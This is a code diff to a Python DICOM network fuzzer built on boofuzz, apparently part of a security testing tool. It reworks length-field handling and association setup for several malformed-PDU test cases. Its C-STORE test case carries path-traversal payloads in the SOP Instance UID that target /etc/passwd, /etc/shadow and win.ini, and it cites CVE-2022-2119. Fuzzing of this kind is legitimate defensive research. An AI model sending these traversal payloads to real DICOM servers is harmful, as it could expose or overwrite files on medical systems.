@@ -28,7 +28,7 @@ CVE coverage / attack rationale:
 import struct
 from typing import List
 
-from boofuzz import Block, Group, Request, Static
+from boofuzz import Block, Group, Request, Size, Static
 
 from oida.fuzz.core.base_fuzzer import BaseFuzzer, CommonState, RequestInfo
 from oida.fuzz.core.config import FuzzerConfig, ProtocolType
@@ -39,6 +39,7 @@ from oida.fuzz.primitives.dynamic import SmartBytes, SmartString, StringContext
 # ---------------------------------------------------------------------------
 APP_CONTEXT_UID = b"1.2.840.10008.3.1.1.1"  # DICOM Application Context Name
 VERIFICATION_SOP = b"1.2.840.10008.1.1"  # Verification SOP Class (C-ECHO)
+STORAGE_SOP = b"1.2.840.10008.5.1.4.1.1.7"  # Secondary Capture Image Storage (C-STORE)
 IMPLICIT_VR_LE = b"1.2.840.10008.1.2"  # Implicit VR Little Endian transfer syntax
 IMPL_CLASS_UID = b"1.2.826.0.1.3680043.8.498.1"  # arbitrary Implementation Class UID
 
@@ -106,20 +107,25 @@ def _user_info() -> bytes:
     return _item(0x50, max_pdu + impl_class)
 
 
-def _assoc_header() -> bytes:
+def _ae_title(title: str) -> bytes:
+    """AE title as the 16-byte space-padded field (truncated if longer)."""
+    return title.encode("ascii", "replace")[:16].ljust(16, b" ")
+
+
+def _assoc_header(called: bytes = CALLED_AE, calling: bytes = CALLING_AE) -> bytes:
     """A-ASSOCIATE-RQ fixed prefix (everything before the variable items)."""
     return (
         struct.pack(">H", 1)  # protocol-version
         + struct.pack(">H", 0)  # reserved
-        + CALLED_AE
-        + CALLING_AE
+        + called
+        + calling
         + b"\x00" * 32  # reserved
     )
 
 
-def _baseline_assoc_body() -> bytes:
+def _baseline_assoc_body(called: bytes = CALLED_AE, calling: bytes = CALLING_AE) -> bytes:
     variable = _app_context() + _pres_context(1, VERIFICATION_SOP, [IMPLICIT_VR_LE]) + _user_info()
-    return _assoc_header() + variable
+    return _assoc_header(called, calling) + variable
 
 
 class DICOMFuzzer(BaseFuzzer):
@@ -150,7 +156,12 @@ class DICOMFuzzer(BaseFuzzer):
         },
     }
 
+    called_ae = CALLED_AE
+    calling_ae = CALLING_AE
+
     def __init__(self, config: FuzzerConfig, connection_factory=None):
+        self.called_ae = _ae_title(config.get_option("called_ae_title", "ANY-SCP"))
+        self.calling_ae = _ae_title(config.get_option("calling_ae_title", "FUZZ-SCU"))
         # DICOM UL rides on a plain TCP stream; rely on the injected factory so
         # tests can substitute MockConnectionFactory (do NOT override _create_socket).
         config.protocol_type = ProtocolType.TCP
@@ -235,9 +246,29 @@ class DICOMFuzzer(BaseFuzzer):
         if self.is_request_enabled("DICOM_AETitle_Overflow"):
             self.session.connect(self._build_aetitle_overflow())
 
+    def _assoc_body(self) -> bytes:
+        return _baseline_assoc_body(self.called_ae, self.calling_ae)
+
+    def _assoc_rq_pdu(self) -> bytes:
+        """Valid A-ASSOCIATE-RQ PDU sent ahead of P-DATA-TF so the SCP is in Sta6."""
+        return _pdu(0x01, self._assoc_body())
+
+    def _assoc_rq_pdu_storage(self) -> bytes:
+        """A-ASSOCIATE-RQ negotiating a Storage SOP Class (for C-STORE cases).
+
+        DICOM_CStore_UID_Traversal sends a C-STORE-RQ whose AffectedSOPClassUID
+        is STORAGE_SOP, so the presentation context negotiated here must match
+        (a Verification-only association has no accepted context for it, and a
+        conformant SCP rejects/aborts the C-STORE before the command set, let
+        alone the traversal UID, is ever parsed).
+        """
+        variable = _app_context() + _pres_context(1, STORAGE_SOP, [IMPLICIT_VR_LE]) + _user_info()
+        body = _assoc_header(self.called_ae, self.calling_ae) + variable
+        return _pdu(0x01, body)
+
     # -- 1. baseline ----------------------------------------------------
     def _build_baseline(self) -> Request:
-        pdu = _pdu(0x01, _baseline_assoc_body())
+        pdu = _pdu(0x01, self._assoc_body())
         return Request(
             "DICOM_Baseline",
             children=(Static("assoc_rq", pdu),),
@@ -295,7 +326,7 @@ class DICOMFuzzer(BaseFuzzer):
 
     # -- 3. PDU length lie ----------------------------------------------
     def _build_pdu_length_lie(self) -> Request:
-        body = _baseline_assoc_body()
+        body = self._assoc_body()
         actual = len(body)
         return Request(
             "DICOM_PDU_Length_Lie",
@@ -303,6 +334,8 @@ class DICOMFuzzer(BaseFuzzer):
                 Static("pdu_type", bytes([0x01, 0x00])),
                 Group(
                     "pdu_length",
+                    # benign default so every listed lie (incl. the first) is a mutation
+                    default_value=struct.pack(">I", actual),
                     values=[
                         b"\x00\x00\x00\x00",  # zero
                         b"\xff\xff\xff\xff",  # max
@@ -324,7 +357,9 @@ class DICOMFuzzer(BaseFuzzer):
         ctx_prefix += bytes([0x30, 0x00])  # abstract-syntax sub-item type + reserved
         pres_prefix = bytes([0x20, 0x00]) + struct.pack(">H", 4 + 4 + len(short_uid))
 
-        prefix = _assoc_header() + _app_context() + pres_prefix + ctx_prefix
+        prefix = (
+            _assoc_header(self.called_ae, self.calling_ae) + _app_context() + pres_prefix
+        ) + ctx_prefix
         # length Group is placed BEFORE the (short, truncated) UID bytes
         body_after_len = short_uid  # tail truncated here on purpose
         body_len = len(prefix) + 2 + len(body_after_len)
@@ -334,6 +369,7 @@ class DICOMFuzzer(BaseFuzzer):
                 Static("pdu_prefix", _pdu_header(0x01, body_len) + prefix),
                 Group(
                     "abstract_syntax_len",
+                    default_value=struct.pack(">H", len(short_uid)),
                     values=[
                         b"\x00\x40",  # 64
                         b"\x01\x00",  # 256
@@ -364,13 +400,15 @@ class DICOMFuzzer(BaseFuzzer):
             children=(
                 Static(
                     "pdu_pdv_prefix",
-                    _pdu_header(0x04, pdu_body_len)
+                    self._assoc_rq_pdu()
+                    + _pdu_header(0x04, pdu_body_len)
                     + struct.pack(">I", pdv_payload_len)
                     + pdv_prefix
                     + tag,
                 ),
                 Group(
                     "element_length",
+                    default_value=struct.pack("<I", len(value)),
                     values=[
                         b"\xff\xff\xff\xff",  # huge length, short value
                         b"\x00\x00\x00\x00",  # zero length
@@ -385,52 +423,101 @@ class DICOMFuzzer(BaseFuzzer):
     # -- 6. C-STORE UID path traversal (CVE-2022-2119 / CVE-2026-56445) --
     def _build_cstore_uid_traversal(self) -> Request:
         traversal = "../../../../etc/passwd"
-        # P-DATA-TF { PDV { ctx-id, msg-control, command set { group length,
-        # elements..., AffectedSOPInstanceUID } } }.  PDU length, PDV length,
-        # (0000,0000) group length and the UID element length are all recomputed
-        # over the rendered (fuzzable) UID so the parser reads the whole payload.
+        pdv_prefix = bytes([0x01, 0x03])
+
+        # All the length/size fields below are boofuzz Size blocks bound to the
+        # variable-length content they cover, so every mutation of
+        # affected_sop_instance_uid -- including the longer fuzz_values, which
+        # are NOT the same length as the default UID -- renders with correct,
+        # matching length fields instead of the lengths computed once for the
+        # default 22-byte UID.
         return Request(
             "DICOM_CStore_UID_Traversal",
             children=(
-                _pdu_block(
-                    "pdu",
-                    0x04,
-                    (
+                Static("assoc_rq", self._assoc_rq_pdu_storage()),
+                Static("pdata_pdu_type_reserved", bytes([0x04, 0x00])),
+                # These Size blocks are structural bookkeeping, not an
+                # additional attack surface: fuzzable=False keeps them from
+                # multiplying the test-case count on top of
+                # affected_sop_instance_uid's own mutations. Lying length
+                # fields are already covered by dedicated requests elsewhere
+                # in this file (DICOM_PDU_Length_Lie, DICOM_SubItem_Length_
+                # Overflow, DICOM_DIMSE_Malformed's element_length Group).
+                Size(
+                    "pdata_pdu_length",
+                    block_name="pdata_body",
+                    length=4,
+                    endian=">",
+                    fuzzable=False,
+                ),
+                Block(
+                    "pdata_body",
+                    children=(
+                        Size(
+                            "pdv_length",
+                            block_name="pdv_payload",
+                            length=4,
+                            endian=">",
+                            fuzzable=False,
+                        ),
                         Block(
-                            name="pdv",
+                            "pdv_payload",
                             children=(
-                                Static("pdv_prefix", bytes([0x01, 0x03])),
+                                Static("pdv_prefix", pdv_prefix),
+                                # (0000,0000) Command Group Length: covers every
+                                # command-set element that follows it, including
+                                # the traversal UID element, whatever length the
+                                # current mutation renders it at.
+                                Static(
+                                    "group_length_hdr",
+                                    struct.pack("<HHI", 0x0000, 0x0000, 4),
+                                ),
+                                Size(
+                                    "group_length_value",
+                                    block_name="command_set",
+                                    length=4,
+                                    endian="<",
+                                    fuzzable=False,
+                                ),
                                 Block(
-                                    name="command_set",
+                                    "command_set",
                                     children=(
-                                        Static("cmd_elements", _command_elements_for_traversal()),
-                                        Block(
-                                            name="uid_element",
-                                            children=(
-                                                # Windows-style and deeper traversal variants
-                                                # are extra mutation candidates on this SAME
-                                                # field (not a sibling block) so each reaches
-                                                # the wire as a clean, standalone UID value.
-                                                SmartString(
-                                                    "affected_sop_instance_uid",
-                                                    traversal,
-                                                    max_len=4096,
-                                                    context=StringContext.PATH,
-                                                    fuzzable=True,
-                                                    fuzz_values=[
-                                                        b"..\\..\\..\\..\\windows\\win.ini",
-                                                        b"../../../../../../etc/shadow",
-                                                        b"....//....//etc/passwd",
-                                                    ],
-                                                ),
-                                            ),
-                                            encoder=_uid_element,
+                                        Static("cmd_head", _command_set_head_for_traversal()),
+                                        # (0000,1000) AffectedSOPInstanceUID
+                                        Static(
+                                            "uid_tag",
+                                            struct.pack("<HH", 0x0000, 0x1000),
+                                        ),
+                                        Size(
+                                            "uid_length",
+                                            block_name="affected_sop_instance_uid",
+                                            length=4,
+                                            endian="<",
+                                            fuzzable=False,
+                                        ),
+                                        # Windows-style and deeper traversal
+                                        # variants are mutation candidates on
+                                        # this SAME field (not a sibling block)
+                                        # so each one reaches the wire as a
+                                        # clean, standalone UID value -- and
+                                        # uid_length/group_length_value/
+                                        # pdv_length/pdata_pdu_length above all
+                                        # track its actual rendered length.
+                                        SmartString(
+                                            "affected_sop_instance_uid",
+                                            traversal,
+                                            max_len=4096,
+                                            context=StringContext.PATH,
+                                            fuzzable=True,
+                                            fuzz_values=[
+                                                b"..\\..\\..\\..\\windows\\win.ini",
+                                                b"../../../../../../etc/shadow",
+                                                b"....//....//etc/passwd",
+                                            ],
                                         ),
                                     ),
-                                    encoder=_with_command_group_length,
                                 ),
                             ),
-                            encoder=lambda b: struct.pack(">I", len(b)) + b,
                         ),
                     ),
                 ),
@@ -439,7 +526,7 @@ class DICOMFuzzer(BaseFuzzer):
 
     # -- 7. PDU-type boundary -------------------------------------------
     def _build_pdu_type_boundary(self) -> Request:
-        body = _baseline_assoc_body()
+        body = self._assoc_body()
         return Request(
             "DICOM_PDU_Type_Boundary",
             children=(
@@ -493,21 +580,28 @@ class DICOMFuzzer(BaseFuzzer):
         )
 
 
-def _command_elements_for_traversal() -> bytes:
-    """C-STORE-RQ command elements preceding AffectedSOPInstanceUID (no group length)."""
+def _command_set_head_for_traversal() -> bytes:
+    """C-STORE-RQ command set elements preceding AffectedSOPInstanceUID.
+
+    (0000,0000) Command Group Length is NOT included here: it is a Size block
+    bound to the whole command_set (this head + the AffectedSOPInstanceUID
+    element), rendered by the caller so it tracks that element's actual
+    mutated length instead of being frozen at a value computed once.
+
+    AffectedSOPClassUID is STORAGE_SOP (not VERIFICATION_SOP): the C-STORE-RQ
+    must name the same SOP class as the presentation context the association
+    negotiated (_assoc_rq_pdu_storage), or a conformant SCP rejects the
+    request before the traversal UID is ever read. CommandDataSetType is
+    0x0101 (no data set present), matching the fact that no data-set PDV
+    follows this command PDV -- a C-STORE-RQ missing this element entirely
+    fails DIMSE command-set decoding (e.g. pynetdicom's
+    ``command_set.CommandDataSetType`` lookup) before AffectedSOPInstanceUID
+    is used to build the destination file path.
+    """
     elements = b""
-    elements += struct.pack("<HHI", 0x0000, 0x0002, len(VERIFICATION_SOP)) + VERIFICATION_SOP
+    elements += struct.pack("<HHI", 0x0000, 0x0002, len(STORAGE_SOP)) + STORAGE_SOP
     elements += struct.pack("<HHI", 0x0000, 0x0100, 2) + struct.pack("<H", 0x0001)
     elements += struct.pack("<HHI", 0x0000, 0x0110, 2) + struct.pack("<H", 0x0001)
     elements += struct.pack("<HHI", 0x0000, 0x0700, 2) + struct.pack("<H", 0x0000)
+    elements += struct.pack("<HHI", 0x0000, 0x0800, 2) + struct.pack("<H", 0x0101)
     return elements
-
-
-def _uid_element(uid: bytes) -> bytes:
-    """(0000,1000) AffectedSOPInstanceUID element with its length over the actual UID."""
-    return struct.pack("<HHI", 0x0000, 0x1000, len(uid)) + uid
-
-
-def _with_command_group_length(elements: bytes) -> bytes:
-    """Prefix (0000,0000) Command Group Length counting every following element byte."""
-    return struct.pack("<HHI", 0x0000, 0x0000, 4) + struct.pack("<I", len(elements)) + elements
